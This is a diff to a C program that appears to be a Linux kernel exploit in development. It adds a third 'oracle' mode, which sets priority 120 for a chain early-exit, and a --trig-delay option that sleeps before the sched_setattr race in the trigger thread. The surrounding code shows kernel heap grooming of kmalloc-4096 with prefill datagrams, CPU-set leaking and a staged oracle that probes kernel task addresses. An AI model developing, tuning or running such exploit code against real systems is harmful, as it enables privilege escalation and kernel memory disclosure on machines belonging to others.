@@ -62,7 +62,8 @@ static int g_do_peek = 0;
 static int g_drain_recheck = 0;
 static int g_marker = 0;
 static int g_oracle = 0;
-static int g_oracle_mode = 0;  /* 1: phprio=0 (skip setprio) 2: setprio early-exit */
+static int g_oracle_mode = 0;  /* 1: phprio=0 (skip setprio) 2: setprio early-exit 3: chain early-exit (waiter prio==task prio) */
+static int g_trig_delay_ms = 0; /* delay in trigger thread after stamp before sched_setattr */
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -651,6 +652,7 @@ static void *s3_trigger_fn(void *arg) {
     pin_cpu(0);
     while (!__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE))
         s3_cpu_relax();
+    if (g_trig_delay_ms > 0) usleep(g_trig_delay_ms * 1000);
     struct sched_attr_min t;
     memset(&t, 0, sizeof t);
     t.size = sizeof t;
@@ -789,7 +791,7 @@ static int stage3_oracle(uint64_t S) {
     g_s3_right = 0;
     g_s3_left = 0;
     g_s3_task = S + S3O_A_OFF;
-    g_s3_prio = 139;
+    g_s3_prio = (g_oracle_mode == 3) ? 120 : 139;
     g_s3_wait = g_s3_target = g_s3_chain = 0;
     g_s3_t_ready = g_s3_f_started = g_s3_t_waiting = 0;
     g_s3_stamped = g_s3_trig_done = g_s3_trig_ret = g_s3_trig_errno = 0;
@@ -1102,6 +1104,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--marker")) g_marker = 1;
         else if (!strcmp(argv[i], "--oracle")) g_oracle = 1;
         else if (!strcmp(argv[i], "--oracle-mode") && i + 1 < argc) g_oracle_mode = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--trig-delay") && i + 1 < argc) g_trig_delay_ms = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
